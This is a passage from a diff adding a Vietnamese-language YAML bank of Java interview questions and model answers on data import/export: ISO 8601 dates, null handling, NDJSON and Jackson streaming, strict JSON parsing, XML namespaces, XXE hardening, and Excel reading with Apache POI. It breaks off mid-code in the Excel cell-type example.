+        knowledge: "Hợp đồng thời gian theo chuẩn ISO 8601 (`LocalDate` cho ngày lịch không múi giờ, `Instant`/`OffsetDateTime` cho thời điểm tuyệt đối kèm offset/UTC), độ phân giải (giây, mili-giây) và quy tắc xử lý giờ mùa hè (DST) khi trao đổi liên múi giờ."
+        answer: |
+          **Trả lời trực diện:**
+          Hợp đồng thời gian phải tuân thủ **ISO 8601** và tách rạch ròi ba khái niệm: **ngày lịch thuần (`LocalDate` `yyyy-MM-dd`)**, **thời điểm toàn cầu (`Instant`/`OffsetDateTime` kèm `Z` hoặc `+07:00`)**, và **độ phân giải/múi giờ mặc định** (khi đối tác cũ không gửi offset), đồng thời dùng `ResolverStyle.STRICT` khi parse.
+
+          **Quy tắc chuẩn hóa thời gian trong import/export:**
+          - **Ngày lịch không gắn giờ (`birthDate`, `checkInDate`):** Dùng `yyyy-MM-dd` (`LocalDate`), tuyệt đối không quy đổi sang UTC để không bị lùi 1 ngày ở múi giờ dương/âm.
+          - **Mốc sự kiện (`createdAt`, `paidAt`):** Bắt buộc có offset hoặc `Z` (`2026-11-29T10:15:30.123Z`), parse thành `Instant`/`OffsetDateTime`; nếu nguồn legacy chỉ gửi `2026-11-29 10:15:30`, hợp đồng phải ghi rõ múi giờ mặc định của nguồn (VD `Asia/Ho_Chi_Minh`) để quy đổi tại cổng tiếp nhận.
+          - **Độ phân giải (Precision):** Chốt rõ mức giây hay mili-giây (`TIMESTAMP(3)` / `TIMESTAMP(6)`) để tránh mất phần lẻ khi đối chiếu lại sau export.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          // Dùng STRICT để chặn ngày không tồn tại như 2026-02-30 (mặc định SMART tự đổi thành 2026-02-28!)
+          DateTimeFormatter strictIsoDate = DateTimeFormatter.ofPattern("uuuu-MM-dd")
+              .withResolverStyle(ResolverStyle.STRICT);
+          LocalDate date = LocalDate.parse(rawDate, strictIsoDate);
+          Instant eventTime = OffsetDateTime.parse(rawTimestamp, DateTimeFormatter.ISO_OFFSET_DATE_TIME).toInstant();
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy `ResolverStyle.STRICT` với ký tự `yyyy` vs `uuuu`:** Trong `DateTimeFormatter` của Java, đặt `ResolverStyle.STRICT` cùng chữ `yyyy` (year-of-era) mà thiếu `G` (era) sẽ ném lỗi `Unable to obtain LocalDate` — bắt buộc dùng **`uuuu-MM-dd`** (year)!
+          - Khi xử lý giờ địa phương qua mốc đổi giờ mùa hè (DST), cần quy định rõ cách xử lý giờ bị nhảy cóc (non-existent gap) và giờ lặp lại hai lần (overlap).
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        question: "Bạn sẽ phân biệt giá trị trống, null và trường hoàn toàn vắng mặt trong dữ liệu đầu vào như thế nào?"
+        knowledge: "Phân biệt ba trạng thái ngữ nghĩa khi nhập dữ liệu: trường vắng mặt (absent — giữ nguyên giá trị cũ khi partial update), `null` tường minh (xóa/đặt rỗng giá trị) và chuỗi rỗng (đặc biệt trong CSV vốn không có ký hiệu `null` riêng nếu không quy ước trước)."
+        answer: |
+          **Trả lời trực diện:**
+          Trong các thao tác nhập/cập nhật (đặc biệt `UPSERT` hoặc `PATCH`), cần phân biệt ba trạng thái: **vắng mặt (absent — không đụng tới giá trị hiện tại)**, **`null` tường minh (xóa giá trị về rỗng)**, và **chuỗi rỗng `""`** — đặc biệt với CSV vốn không phân biệt được `null` và `""` nếu không có quy ước từ trước.
+
+          **So sánh cách xử lý theo định dạng:**
+          - **Trong JSON (hỗ trợ đủ 3 trạng thái):** Có thể phân biệt `{"phone": null}` (xóa SĐT), `{"phone": ""}` (chuỗi rỗng — thường chuẩn hóa thành `null` hoặc báo lỗi validation) và `{}` không có key `"phone"` (giữ nguyên SĐT cũ). Trong Java, dùng kiểu bọc `Optional`/`JsonNullable<T>` hoặc kiểm tra `JsonNode.has("phone")` để tách biệt `absent` vs `explicit null`.
+          - **Trong CSV (chỉ có văn bản thuần):** `, ,` và `,"",` đều là ô trống. Hợp đồng CSV phải chốt rõ:
+            1. Trong chế độ `UPSERT`: ô trống có nghĩa là *"giữ nguyên giá trị cũ"* hay *"xóa trường thành NULL"* (hoặc dùng token đặc biệt như `\N` / `__CLEAR__` để xóa tường minh).
+            2. Không cho phép `""` lọt vào DB làm chuỗi rỗng khi cột mang nghĩa tùy chọn -> chuẩn hóa `trim()` rỗng về `null`.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          // Phân biệt absent vs explicit null trong JSON partial update bằng Jackson JsonNode
+          if (node.has("discountNote")) {
+              String note = node.get("discountNote").isNull() ? null : node.get("discountNote").asText().trim();
+              entity.setDiscountNote(note); // Có mặt trong payload -> cập nhật (kể cả xóa về null)
+          } // Nếu không has("discountNote") -> absent -> giữ nguyên giá trị cũ trong DB
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy với `String` trong Java Bean Validation:** DTO thông thường không phân biệt được field bị bỏ qua trong JSON và field truyền `"field": null` (cả hai đều thành `null` trong POJO!), nên với API cập nhật từng phần phải dùng wrapper `JsonNullable<T>` hoặc `Map`/`JsonNode`.
+          - Với CSV `UPSERT`, nếu coi ô trống là "xóa về NULL", một file cập nhật chỉ sửa cột giá mà để trống cột mô tả sẽ xóa sạch mô tả của hàng nghìn sản phẩm!
+        readmeRelated:
+          anchorList: []
+  - groupID: 3
+    groupName: JSON, XML, Excel và định dạng chuyên dụng
+    questions:
+      - index: 0
+        question: "Bạn sẽ lựa chọn giữa một tài liệu JSON lớn và nhiều bản ghi JSON theo dòng để xử lý khối lượng dữ liệu lớn ra sao?"
+        knowledge: "Đánh đổi giữa mảng JSON đơn lẻ (đòi hỏi cấu trúc bao bọc hợp lệ toàn tệp và khó cắt lô độc lập) với NDJSON / JSON Lines (mỗi dòng một JSON object độc lập giúp đọc/ghi tuần tự theo dòng, dễ nối tiếp, phục hồi lỗi từng dòng và chia song song)."
+        answer: |
+          **Trả lời trực diện:**
+          Với khối lượng dữ liệu lớn (hàng trăm nghìn đến hàng triệu bản ghi), mình ưu tiên **NDJSON / JSON Lines** (mỗi dòng là một JSON object độc lập) thay vì một mảng JSON lớn `[...]` duy nhất, vì NDJSON cho phép đọc/ghi tuần tự, dễ cắt lô xử lý song song và phục hồi lỗi ở từng dòng riêng lẻ.
+
+          **Bảng so sánh JSON Array đơn lẻ vs NDJSON (`.ndjson` / `.jsonl`):**
+
+          | Tiêu chí | Một tài liệu JSON Array (`[...]`) | NDJSON / JSON Lines |
+          |---|---|---|
+          | **Streaming & Bộ nhớ** | Cần streaming token parser (`JsonParser`), khó chia file cho nhiều worker. | Dùng `BufferedReader.readLine()` kết hợp parse từng object; chia chunk cực dễ (`split -l`). |
+          | **Khả năng ghi nối tiếp (Append)** | Khó append nếu đã đóng dấu `]`; nếu crash giữa chừng toàn file hỏng cú pháp. | Ghi thêm dòng mới đơn giản; nếu crash ở dòng cuối, các dòng trước vẫn hợp lệ. |
+          | **Xử lý lỗi từng bản ghi** | Lỗi cú pháp ở giữa mảng dễ làm gãy parser cả phần sau. | Lỗi JSON ở dòng `k` chỉ làm hỏng dòng `k`, parser đọc tiếp dòng `k+1` bình thường. |
+          | **Tương thích công cụ chuẩn** | Hỗ trợ mặc định bởi mọi trình duyệt/REST API tiêu chuẩn. | Phổ biến cho ETL, log/event export, BigQuery/Elasticsearch bulk API. |
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```json
+          {"id":101,"sku":"A1","qty":5}
+          {"id":102,"sku":"B2","qty":12}
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy với NDJSON:** Một giá trị chuỗi bên trong JSON object vẫn có thể chứa `\n` dưới dạng escape `\\n` (2 ký tự `\` và `n`) chứ **không bao giờ chứa ký tự xuống dòng thật** -> vì thế mỗi dòng vật lý trong NDJSON luôn tương ứng đúng 1 bản ghi!
+          - Khi vẫn buộc phải nhận JSON Array lớn từ bên ngoài, không dùng `readValue(..., List.class)` mà phải dùng Jackson Streaming `JsonParser`.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ triển khai đọc JSON dạng luồng trong Java để tránh giữ toàn bộ nội dung trong bộ nhớ như thế nào?"
+        knowledge: "Mô hình Streaming API trong Java (như Jackson `JsonParser` với `nextToken()` hoặc Jakarta JSON-P): đọc từng token tuần tự theo luồng mà chỉ giải mã từng phần tử mảng vào đối tượng nhỏ, giữ bộ nhớ heap ở mức hằng số `O(1)` thay vì nạp toàn bộ DOM/tree."
+        answer: |
+          **Trả lời trực diện:**
+          Để đọc tệp JSON mảng lớn mà giữ mức heap JVM ổn định `O(1)`, mình dùng **Jackson Streaming API (`JsonParser`)** duyệt từng token qua `nextToken()`, khi tới từng phần tử object bên trong mảng thì gọi `objectMapper.readValue(parser, ItemDto.class)` để giải mã và đẩy đi xử lý theo lô ngay rồi giải phóng.
+
+          **Cơ chế tiết kiệm bộ nhớ của Streaming Parser:**
+          - **Thay vì `readTree()` hay `readValue(file, List<ItemDto>)`:** Hai cách này dựng toàn bộ cây `JsonNode` hoặc danh sách hàng trăm nghìn POJO trong RAM trước khi xử lý dòng đầu tiên -> dễ `OutOfMemoryError`.
+          - **Kết hợp Streaming + Data Binding (`JsonParser` + `readValue`):** Dùng `JsonParser` lướt qua dấu `[` (`START_ARRAY`), rồi ở mỗi `START_OBJECT` bên trong, `ObjectMapper` chỉ deserialize **đúng một object** vào DTO nhỏ, validate và tích lũy vào buffer 500 bản ghi rồi xả xuống DB — GC thu hồi ngay các DTO cũ.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          try (JsonParser p = objectMapper.createParser(inputStream)) {
+              if (p.nextToken() != JsonToken.START_ARRAY) throw new IllegalStateException("Kỳ vọng JSON array");
+              while (p.nextToken() == JsonToken.START_OBJECT) {
+                  OrderDto item = objectMapper.readValue(p, OrderDto.class); // Chỉ giữ 1 object tại 1 thời điểm
+                  batchProcessor.accept(item);
+              }
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy nếu file là JSON bọc ngoài (`{"meta": {...}, "items": [...]}`):** Dùng `while (p.nextToken() != null)` tìm đến tên trường `"items"` (`JsonToken.FIELD_NAME`), nhảy vào `START_ARRAY` rồi mới đọc từng object; phần `"meta"` đọc riêng bằng `readValue` trước đó.
+          - Để chính xác số dòng/cột khi báo lỗi cú pháp JSON, có thể gọi `p.currentLocation().getLineNr()` và `getColumnNr()`.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ xử lý các trường JSON không nhận diện được, khóa trùng hoặc sai kiểu dữ liệu theo chính sách nào?"
+        knowledge: "Các chính sách xử lý bất thường trong bộ giải mã JSON (như Jackson `DeserializationFeature`): fail-fast khi gặp trường lạ (`FAIL_ON_UNKNOWN_PROPERTIES`) hay bỏ qua có log cảnh báo, phát hiện khóa trùng (`STRICT_DUPLICATE_DETECTION`) và cấm ép kiểu ngầm sai loại dữ liệu."
+        answer: |
+          **Trả lời trực diện:**
+          Trong bộ giải mã JSON (như Jackson), cần cấu hình tường minh theo hợp đồng dữ liệu: **cấm khóa trùng (`STRICT_DUPLICATE_DETECTION`)**, **cấm ép kiểu ngầm sai loại** (như số `123` tự biến thành chuỗi `"123"` hoặc float bị cắt lẻ vào `int`), và chọn chính sách rõ ràng cho trường lạ (bỏ qua có log cảnh báo ở chế độ Tolerant Reader, hoặc từ chối ở chế độ hợp đồng đóng).
+
+          **Ba chính sách cụ thể cần thiết lập:**
+          - **Trường lạ (Unknown Properties):** Nếu tích hợp nhiều phiên bản đối tác theo Tolerant Reader -> tắt `FAIL_ON_UNKNOWN_PROPERTIES` để không vỡ khi đối tác thêm trường mới; nhưng nếu kiểm soát hợp đồng đóng chặt (ngăn gõ nhầm tên trường như `emial` thay cho `email`) -> bật `FAIL_ON_UNKNOWN_PROPERTIES = true` (hoặc dùng `DeserializationProblemHandler` để log cảnh báo).
+          - **Khóa trùng trong cùng object (`{"role":"USER","role":"ADMIN"}`):** Mặc định nhiều parser ghi đè lấy giá trị cuối gây lỗ hổng bảo mật/lỗi logic -> bắt buộc bật `JsonParser.Feature.STRICT_DUPLICATE_DETECTION` để từ chối ngay.
+          - **Sai kiểu dữ liệu (Coercion):** Jackson mặc định cho phép ép `12.9` thành `12` (`ACCEPT_FLOAT_AS_INT`) hoặc `"123"` thành `123` -> trong import tài chính phải tắt coercion ngầm (`CoercionConfig` / `ALLOW_COERCION_OF_SCALARS = false`) để bắt lỗi sai kiểu chính xác.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          ObjectMapper strictMapper = JsonMapper.builder()
+              .enable(StreamReadFeature.STRICT_DUPLICATE_DETECTION)
+              .enable(DeserializationFeature.FAIL_ON_UNKNOWN_PROPERTIES)
+              .disable(DeserializationFeature.ACCEPT_FLOAT_AS_INT)
+              .disable(MapperFeature.ALLOW_COERCION_OF_SCALARS)
+              .build();
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy `FAIL_ON_NULL_FOR_PRIMITIVES`:** Trong Java POJO dùng kiểu `int` hoặc `boolean` nguyên thủy, nếu JSON truyền `"qty": null`, Jackson mặc định gán thành `0` hoặc `false` thay vì báo lỗi! Phải bật `FAIL_ON_NULL_FOR_PRIMITIVES = true` (hoặc dùng wrapper `Integer`/`Boolean` + `@NotNull`).
+          - Cấu hình strict mapping nên tách riêng một `ObjectMapper` chuyên cho Import Pipeline để không ảnh hưởng tới các REST client nội bộ cần Tolerant Reader.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ ánh xạ các cấu trúc JSON lồng nhau vào mô hình dữ liệu nội bộ mà vẫn giữ thông tin đường dẫn lỗi như thế nào?"
+        knowledge: "Kỹ thuật ánh xạ cấu trúc cây lồng nhau và mảng con sang mô hình nội bộ có gắn ngữ cảnh vị trí (JSON Pointer / đường dẫn dạng `items[2].price`) xuyên suốt quá trình deserialization và validation để báo lỗi chính xác tới phần tử con."
+        answer: |
+          **Trả lời trực diện:**
+          Để báo lỗi chính xác tới từng phần tử lồng nhau (như `orders[14].items[2].price`), mình duy trì **ngữ cảnh đường dẫn (JSON Pointer / Path Stack)** xuyên suốt cả hai pha: pha giải mã JSON (đọc `JsonParser.getParsingContext()` hoặc `JsonMappingException.getPath()`) và pha validate Bean Validation/custom validator.
+
+          **Cơ chế giữ đường dẫn lỗi qua 2 pha:**
+          - **Pha Deserialization (Jackson):** Khi gặp lỗi kiểu dữ liệu hay trường lạ sâu bên trong cây JSON, `JsonMappingException` / `MismatchedInputException` tự lưu danh sách `getPath()` (`Reference` gồm tên field và index mảng `[2]`), giúp dựng chuỗi chuẩn dạng `items[2].unitPrice` (hoặc RFC 6901 JSON Pointer `/items/2/unitPrice`).
+          - **Pha Validation nghiệp vụ:** Khi validate các đối tượng lồng nhau (`@Valid List<ItemDto> items`), Jakarta Bean Validation (`ConstraintViolation.getPropertyPath()`) tự động giữ đường dẫn phân cấp. Với validator tự viết, truyền thêm tiền tố `path` (ví dụ `validateItem(item, "items[" + idx + "]")`) để gom lỗi kèm tọa độ đầy đủ.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          catch (JsonMappingException jme) {
+              String jsonPath = jme.getPath().stream()
+                  .map(ref -> ref.getFieldName() != null ? "." + ref.getFieldName() : "[" + ref.getIndex() + "]")
+                  .collect(Collectors.joining()).replaceFirst("^\\.", "");
+              errors.add(new ImportError(recordNo, jsonPath, "INVALID_FORMAT", jme.getOriginalMessage()));
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy dùng `Map<String, Object>` chung chung để parse trước:** Nếu giải mã thành `Map` lồng nhau thô rồi mới kiểm tra tay thiếu ngữ cảnh đường dẫn, người dùng chỉ nhận được thông báo chung chung `"Giá phải > 0"` mà không biết sai ở dòng hàng thứ mấy trong đơn hàng 50 mặt hàng!
+          - Khi báo đường dẫn lỗi cho người dùng cuối, tránh rò rỉ tên class Java nội bộ trong thông báo `getOriginalMessage()` mà chuẩn hóa sang mã lỗi + `jsonPath`.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Bạn sẽ phân tích tác động của namespace và schema XML đối với việc kiểm tra và ánh xạ tài liệu như thế nào?"
+        knowledge: "Vai trò của XML Namespace (tránh đụng độ tên thẻ giữa các chuẩn tích hợp qua URI và prefix) và kiểm chứng cấu trúc bằng XSD (XML Schema Definition), bao gồm yêu cầu bộ phân tích phải bật `namespace-aware` mới ánh xạ đúng."
+        answer: |
+          **Trả lời trực diện:**
+          **XML Namespace** dùng URI để phân biệt các thẻ trùng tên giữa những chuẩn khác nhau (ví dụ `<Header>` của chuẩn vận chuyển vs `<Header>` của chữ ký số), còn **XSD (XML Schema Definition)** kiểm chứng chặt cấu trúc, thứ tự thẻ và kiểu dữ liệu trước khi ánh xạ — và bộ phân tích XML bắt buộc phải bật **`setNamespaceAware(true)`**.
+
+          **Tác động thực tế lên kiểm tra và ánh xạ:**
+          - **Namespace quan trọng là URI, không phải prefix:** `<ns1:Invoice xmlns:ns1="urn:tax:v2">` và `<inv:Invoice xmlns:inv="urn:tax:v2">` hoàn toàn **tương đương** về mặt ngữ nghĩa XML; mã Java không được hardcode tên prefix (`ns1:`) mà phải đối chiếu bằng cặp `(namespaceURI, localName)`.
+          - **XSD Validation tích hợp lúc đọc stream:** Có thể gắn `Schema` (`SchemaFactory` biên dịch từ `.xsd`) thẳng vào `Validator` hoặc `SAXParserFactory`/`JAXB Unmarshaller` để kiểm tra cấu trúc ngay khi đọc tệp, chặn mọi thiếu thẻ, sai thứ tự `<xs:sequence>` hoặc sai pattern trước khi chạy logic nghiệp vụ.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          DocumentBuilderFactory dbf = DocumentBuilderFactory.newInstance();
+          dbf.setNamespaceAware(true); // Bắt buộc bật để nhận diện đúng URI namespace và XSD
+          SchemaFactory sf = SchemaFactory.newInstance(XMLConstants.W3C_XML_SCHEMA_NS_URI);
+          Schema schema = sf.newSchema(new StreamSource(xsdStream));
+          schema.newValidator().validate(new StreamSource(xmlStream)); // Kiểm chứng XSD streaming
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy quên `dbf.setNamespaceAware(true)`:** Mặc định trong Java JDK, `DocumentBuilderFactory` có `namespaceAware = false`! Khi để mặc định `false`, parser coi `ns1:Invoice` là tên thẻ thuần và bỏ qua hoàn toàn namespace, làm XPath/XSD/DOM lookup thất bại hoặc khớp nhầm.
+          - Không dùng XPath thô không gắn `NamespaceContext` cho XML có default namespace (`xmlns="..."`), vì truy vấn `//Invoice` sẽ trả về rỗng.
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        question: "Bạn sẽ cấu hình bộ phân tích XML để giảm rủi ro từ thực thể ngoài và tham chiếu tới tài nguyên không đáng tin cậy ra sao?"
+        knowledge: "Các lỗ hổng bảo mật XML kinh điển: XXE (XML External Entity) đọc tệp cục bộ/SSRF và Billion Laughs (Entity Expansion bomb); cách vô hiệu hóa `DOCTYPE`, external general/parameter entities và bật `FEATURE_SECURE_PROCESSING` trên `DocumentBuilderFactory`/`SAXParserFactory`/`XMLInputFactory`."
+        answer: |
+          **Trả lời trực diện:**
+          Mọi bộ phân tích XML đọc dữ liệu từ bên ngoài đều có nguy cơ bị tấn công **XXE (XML External Entity — đọc trộm tệp `/etc/passwd` hoặc SSRF)** và **Billion Laughs (XML bomb gây tràn RAM/CPU)**; cách phòng thủ chuẩn là **tắt hoàn toàn `DOCTYPE`** hoặc tắt toàn bộ external entities kèm bật `FEATURE_SECURE_PROCESSING` và giới hạn kích thước mở rộng thực thể.
+
+          **Cấu hình bảo mật chuẩn theo từng API XML trong Java:**
+          - **Với `DocumentBuilderFactory` / `SAXParserFactory`:** Đặt `disallow-doctype-decl = true` (mạnh nhất, chặn luôn cả `<!DOCTYPE>`), tắt `external-general-entities` và `external-parameter-entities`, tắt `load-external-dtd`, tắt `XInclude`, và bật `XMLConstants.FEATURE_SECURE_PROCESSING`.
+          - **Với StAX (`XMLInputFactory`):** Đặt `SUPPORT_DTD = false` và `IS_SUPPORTING_EXTERNAL_ENTITIES = false`.
+          - **Với `SchemaFactory` / `Validator` / `TransformerFactory`:** Đặt `ACCESS_EXTERNAL_DTD = ""` và `ACCESS_EXTERNAL_SCHEMA = ""` (hoặc `ACCESS_EXTERNAL_STYLESHEET = ""`) để chặn tải XSD/XSLT từ URL mạng lạ.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          DocumentBuilderFactory dbf = DocumentBuilderFactory.newInstance();
+          dbf.setFeature(XMLConstants.FEATURE_SECURE_PROCESSING, true);
+          dbf.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
+          dbf.setFeature("http://xml.org/sax/features/external-general-entities", false);
+          dbf.setFeature("http://xml.org/sax/features/external-parameter-entities", false);
+          dbf.setXIncludeAware(false);
+          dbf.setExpandEntityReferences(false);
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy quên cấu hình `Validator` / `TransformerFactory`:** Nhiều nhóm khóa rất kỹ `DocumentBuilderFactory` nhưng lại quên khóa `SchemaFactory` hoặc `SAXTransformerFactory` dùng ngay bước trước/sau đó — kẻ tấn công vẫn khai thác SSRF được qua đường XSD/XSLT!
+          - Khi dùng Jackson `XmlMapper` (dựa trên Woodstox/StAX), phải kiểm tra phiên bản Woodstox đã tắt DTD/external entities mặc định hay cấu hình tường minh trên `XMLInputFactory`.
+        readmeRelated:
+          anchorList: []
+      - index: 6
+        question: "Bạn sẽ chọn mô hình xử lý XML dạng sự kiện hay dạng cây dựa trên kích thước và thao tác cần thực hiện như thế nào?"
+        knowledge: "So sánh mô hình cây (DOM — nạp toàn bộ vào RAM, cho phép truy vấn XPath/sửa đổi tự do, phù hợp tệp nhỏ) với mô hình sự kiện (SAX push-parser và StAX pull-parser — tiêu thụ RAM thấp, đi một chiều, phù hợp tệp rất lớn hoặc lọc dữ liệu luồng)."
+        answer: |
+          **Trả lời trực diện:**
+          Với tệp XML nhỏ (`< vài MB`) cần truy vấn ngẫu nhiên qua XPath hoặc chỉnh sửa cấu trúc cây, mình chọn mô hình cây (**DOM**); còn với tệp XML hàng trăm MB–GB hoặc xử lý luồng nhập/xuất tuần tự, mình chọn mô hình sự kiện (**StAX** pull-parser hoặc **SAX** push-parser) để giữ RAM ở mức `O(1)`.
+
+          **Bảng so sánh DOM vs SAX vs StAX:**
+
+          | Tiêu chí | DOM (Tree-based) | SAX (Event Push) | StAX (Event Pull) |
+          |---|---|---|---|
+          | **Tiêu thụ bộ nhớ** | Rất cao (nạp toàn cây XML vào heap, gấp 5–10x dung lượng tệp). | Rất thấp (`O(1)`). | Rất thấp (`O(1)`). |
+          | **Cách điều khiển** | Truy cập ngẫu nhiên hai chiều, sửa cây, XPath. | Bị động: parser đẩy callback `startElement` liên tục. | Chủ động: code gọi `reader.next()` lấy sự kiện theo nhịp riêng. |
+          | **Đọc & Ghi kết hợp** | Dễ đọc và xuất lại cùng lúc. | Chỉ đọc (không hỗ trợ ghi trực tiếp). | Hỗ trợ cả đọc (`XMLStreamReader`) và ghi (`XMLStreamWriter`). |
+
+          **Ví dụ minh họa ngắn gọn (StAX kết hợp JAXB giải mã từng phần tử lớn):**
+          ```java
+          XMLStreamReader xr = safeXmlInputFactory.createXMLStreamReader(inputStream);
+          while (xr.hasNext()) {
+              if (xr.next() == XMLStreamConstants.START_ELEMENT && "Order".equals(xr.getLocalName())) {
+                  OrderDto dto = jaxbUnmarshaller.unmarshal(xr, OrderDto.class).getValue(); // Giải mã 1 nút con
+                  processBatch(dto);
+              }
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Tại sao thường ưu tiên StAX hơn SAX trong ứng dụng hiện đại?** Với StAX (pull-parser), lập trình viên chủ động kiểm soát vòng lặp `while`, dễ dừng đọc sớm (early exit), dễ áp dụng backpressure và kết hợp giải mã từng subtree bằng JAXB/Jackson `XmlMapper` rất gọn.
+          - Đừng quên cả StAX lẫn SAX đều **chỉ đi một chiều (forward-only)** — không thể quay ngược đọc lại thẻ trước đó nếu không tự lưu biến trạng thái.
+        readmeRelated:
+          anchorList: []
+      - index: 7
+        question: "Bạn sẽ xác định sheet, hàng tiêu đề và vùng dữ liệu khi nhập một workbook Excel có cấu trúc không đồng nhất ra sao?"
+        knowledge: "Các tình huống thực tế của workbook Excel (`.xlsx`): chọn sheet theo tên hoặc định danh ổn định thay vì chỉ số, dò tìm dòng tiêu đề động bỏ qua các dòng ghi chú/trình bày phía trên, xử lý ô gộp (merged cells), dòng trống cuối và cột ẩn."
+        answer: |
+          **Trả lời trực diện:**
+          Khi nhập workbook Excel do người dùng tạo, không bao giờ mặc định dữ liệu luôn bắt đầu ở `sheet(0)` và `row(0)`; mình xác định sheet theo **tên chuẩn** (hoặc tìm sheet chứa tập cột nhận diện), **dò quét tìm dòng tiêu đề động** trong `N` dòng đầu, tách xử lý **merged cells** và cắt bỏ các dòng trống kéo dài ở cuối sheet.
+
+          **Kỹ thuật xử lý workbook không đồng nhất:**
+          - **Chọn Sheet ổn định:** Người dùng hay chèn thêm sheet "Hướng dẫn" ở vị trí `0`, làm lệch chỉ số sheet. Hãy tra cứu theo tên (`workbook.getSheet("Orders")`, bỏ qua ẩn/hidden sheet) hoặc rà sheet đầu tiên khớp header bắt buộc.
+          - **Dò dòng tiêu đề động (Header Detection):** Nhiều biểu mẫu có 3–5 dòng logo/tiêu đề báo cáo phía trên. Quét `15` dòng đầu, chọn dòng đầu tiên khớp đủ tối thiểu các cột khóa bắt buộc (ví dụ `sku`, `qty`, `price`), và chỉ đọc dữ liệu từ `headerRow + 1`.
+          - **Xử lý Merged Cells & Dòng trống:** Nếu có ô gộp ở vùng dữ liệu, cần tra `sheet.getMergedRegions()` để nhân bản giá trị ô góc trên-trái (hoặc từ chối file có merge trong vùng bảng dữ liệu); đồng thời dừng/bỏ qua khi gặp dòng toàn khoảng trắng (Excel hay lưu hàng nghìn dòng trống có format cũ khiến `getLastRowNum()` bị thổi phồng).
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          Sheet sheet = Optional.ofNullable(workbook.getSheet("Transactions"))
+              .orElseThrow(() -> new ImportException("Thiếu sheet 'Transactions'"));
+          int headerRowIdx = findHeaderRowIndex(sheet, Set.of("tx_id", "amount"), 15);
+          for (int r = headerRowIdx + 1; r <= sheet.getLastRowNum(); r++) {
+              Row row = sheet.getRow(r);
+              if (isBlankRow(row)) continue; // Bỏ qua dòng trống do định dạng thừa của Excel
+              parseRow(row, colIndexMap);
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy với `sheet.iterator()` vs `for (int r = ...)`:** `sheet.rowIterator()` và `row.cellIterator()` của Apache POI **nhảy cóc qua các dòng/ô `null` chưa từng được tạo**, khiến chỉ số ô không khớp thứ tự cột -> luôn truy cập ô theo `row.getCell(colIdx, Row.MissingCellPolicy.RETURN_BLANK_AS_NULL)`.
+          - Khi file `.xlsx` rất lớn (`> 50MB`), chuyển sang đọc sự kiện SAX trên XML bên trong `.xlsx` (POI `XSSFReader` hoặc FastExcel) thay vì nạp toàn bộ `XSSFWorkbook` vào RAM.
+        readmeRelated:
+          anchorList: []
+      - index: 8
+        question: "Bạn sẽ xử lý ô Excel chứa công thức, ngày tháng và giá trị đã định dạng để tránh hiểu sai dữ liệu như thế nào?"
+        knowledge: "Cấu trúc lưu trữ ô trong Excel (kiểu chuỗi, số, boolean, công thức, và ngày tháng lưu dưới dạng số thực serial date kèm format hiển thị): đọc giá trị đã tính (cached formula result) hoặc dùng `FormulaEvaluator`, phân biệt chuỗi hiển thị đã format với giá trị gốc chính xác."
+        answer: |
+          **Trả lời trực diện:**
+          Trong file `.xlsx`, Excel lưu ngày tháng dưới dạng **số thực serial** kèm format hiển thị và lưu công thức tách biệt với giá trị đã tính; do đó không được đọc mù bằng `DataFormatter.formatCellValue()` cho dữ liệu số/tiền tệ mà phải phân nhánh đúng theo **`CellType`** (`STRING`, `NUMERIC` + `DateUtil.isCellDateFormatted`, `BOOLEAN`, `FORMULA`).
+
+          **Cách đọc chính xác từng kiểu ô Excel:**
+          - **Ô số vs Ô ngày (`CellType.NUMERIC`):** Excel không có kiểu `DATE` riêng — ngày `2026-11-29` thực chất được lưu là số `46355.0`! Luôn kiểm tra `DateUtil.isCellDateFormatted(cell)` trước: nếu `true` thì đọc `cell.getLocalDateTimeCellValue()` (hoặc `getDateCellValue()`); nếu `false` thì đọc `BigDecimal.valueOf(cell.getNumericCellValue())` (hoặc dùng `NumberToTextConverter.toText()` để tránh sai số thập phân nhị phân).
+          - **Ô công thức (`CellType.FORMULA`):** Kiểm tra `cell.getCachedFormulaResultType()` để đọc nhanh giá trị đã lưu sẵn từ Excel, hoặc dùng `FormulaEvaluator.evaluate(cell)` nếu file được sinh bởi công cụ không tính sẵn cache.
+          - **Chuỗi hiển thị đã format vs Giá trị gốc:** Một ô tiền có giá trị thật `1234.5678` nhưng Excel định dạng hiển thị `$1,235` -> dùng `DataFormatter` sẽ làm **mất độ chính xác** của phần lẻ thập phân! Chỉ dùng `DataFormatter` cho cột mã văn bản (VD mã bưu chính/SĐT bị gõ nhầm thành số).
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          CellType type = cell.getCellType() == CellType.FORMULA
+              ? cell.getCachedFormulaResultType() : cell.getCellType();
+          Object value = switch (type) {
+              case STRING -> cell.getStringCellValue();
